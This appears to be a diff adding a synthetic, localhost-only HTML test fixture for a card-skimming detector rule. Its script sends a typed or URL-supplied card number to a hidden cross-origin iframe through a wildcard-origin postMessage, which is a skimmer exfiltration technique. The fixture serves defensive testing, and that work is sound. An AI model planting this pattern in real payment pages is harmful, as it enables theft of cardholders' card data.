@@ -1,0 +1,29 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule B12 (T12). Technique: typed PAN passed
+     via postMessage to a same-page hidden cross-origin iframe. The iframe
+     deliberately does NOT forward the value anywhere, isolating the
+     postMessage channel. Blast radius: none. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T12 postMessage</title></head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+    <button id="go" type="button">Run</button>
+    <iframe
+      id="sink-frame"
+      src="https://unknown.localhost/listener"
+      style="display: none"
+    ></iframe>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        const started = Date.now();
+        document.getElementById("sink-frame").contentWindow?.postMessage(pan, "*");
+        window.__cgSettled = { started };
+      });
+    </script>
+  </body>
+</html>
